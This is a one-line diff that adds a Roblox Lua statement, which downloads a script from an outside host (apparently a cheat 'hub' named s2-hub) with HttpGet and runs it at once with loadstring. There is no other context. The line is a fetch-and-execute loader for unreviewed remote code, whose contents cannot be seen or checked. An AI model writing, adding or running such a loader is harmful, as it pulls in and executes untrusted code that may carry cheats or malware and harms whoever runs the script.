@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.zeusvip.app/c/fd17cfbd3cf8af2d-s2-hub.lua"))()
